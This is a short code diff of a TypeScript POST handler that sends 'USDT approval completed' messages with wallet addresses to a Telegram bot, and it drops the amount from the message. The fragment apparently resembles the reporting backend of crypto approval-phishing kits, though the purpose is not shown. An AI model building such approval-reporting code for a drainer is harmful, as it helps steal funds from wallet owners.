@@ -14,8 +14,7 @@ export async function POST(req: Request) {
 
     const message =
       `USDT approval completed\n` +
-      `Wallet: ${address}\n` +
-      `Amount: ${amount} USDT`;
+      `Wallet: ${address}\n`;
 
     const telegramResponse = await fetch(
       `https://api.telegram.org/bot${token}/sendMessage`,
